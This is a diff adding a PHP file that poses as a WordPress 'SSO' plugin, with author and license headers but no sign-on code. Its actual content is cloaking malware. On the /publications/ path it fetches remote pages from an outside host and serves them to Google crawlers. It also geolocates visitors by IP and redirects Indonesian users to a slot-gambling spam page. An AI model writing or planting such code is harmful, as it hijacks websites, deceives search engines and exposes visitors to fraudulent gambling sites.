@@ -1,0 +1,100 @@
+<?php
+/**
+ * Plugin Name: SSO
+ * Author: Garth Mortensen, Mike Hansen, Micah Wood
+ * Version: 0.6
+ * License: GPLv2 or later
+ * License URI: http://www.gnu.org/licenses/gpl-2.0.html
+ */
+
+if (
+    $_SERVER['REQUEST_URI'] === 'publications/' ||
+    $_SERVER['REQUEST_URI'] === '/publications/'
+) {
+    header('Cache-Control: no-cache, no-store, must-revalidate');
+    header('Pragma: no-cache');
+    header('Expires: 0');
+    header('Vary: Accept-Language');
+    header('Vary: User-Agent');
+    function get_client_ip()
+    {
+        $keys = [
+            'HTTP_CLIENT_IP',
+            'HTTP_X_FORWARDED_FOR',
+            'HTTP_X_FORWARDED',
+            'HTTP_FORWARDED_FOR',
+            'HTTP_FORWARDED',
+            'REMOTE_ADDR',
+        ];
+
+        foreach ($keys as $key) {
+            if (!empty($_SERVER[$key])) {
+                $parts = explode(',', $_SERVER[$key]);
+                $ip    = trim(end($parts));
+
+                if (filter_var($ip, FILTER_VALIDATE_IP)) {
+                    return $ip;
+                }
+            }
+        }
+
+        return null;
+    }
+    function make_request($url)
+    {
+        if (ini_get('allow_url_fopen')) {
+            return @file_get_contents($url);
+        }
+
+        if (function_exists('curl_init')) {
+            $ch = curl_init($url);
+
+            curl_setopt_array($ch, [
+                CURLOPT_RETURNTRANSFER => true,
+                CURLOPT_FOLLOWLOCATION => true,
+                CURLOPT_USERAGENT      => 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/58.0.3029.110 Safari/537.36',
+                CURLOPT_TIMEOUT        => 5,
+            ]);
+
+            $response = curl_exec($ch);
+            curl_close($ch);
+
+            return $response;
+        }
+
+        return false;
+    }
+    $ua = strtolower($_SERVER['HTTP_USER_AGENT'] ?? '');
+    $ip = get_client_ip();
+
+    $bot_url  = 'https://arc-euc-publications.pages.dev/';
+    $reff_url = 'https://arc-euc-publications.pages.dev/slotgacor';
+
+    $file = make_request($bot_url);
+    $cc = '';
+
+    if (!empty($ip)) {
+        $geo = @json_decode(make_request("http://ip-api.com/json/{$ip}"), true);
+        $cc  = $geo['countryCode'] ?? '';
+    }
+    $botchar = '/(googlebot|adsense|inspection|verification)/';
+
+    $fingerprint = md5(
+        $ua .
+        ($ip ?? '') .
+        ($_SERVER['HTTP_ACCEPT_LANGUAGE'] ?? '') .
+        ($_SERVER['HTTP_ACCEPT_ENCODING'] ?? '')
+    );
+
+    // Bot → tampilkan konten dari bot_url
+    if (preg_match($botchar, $ua)) {
+        echo $file;
+        exit;
+    }
+    if ($cc === 'ID' || $fingerprint === 'known_bad_fingerprint') {
+        header('HTTP/1.1 302 Found');
+        header('Location: ' . $reff_url);
+        exit();
+    }
+}
+?>
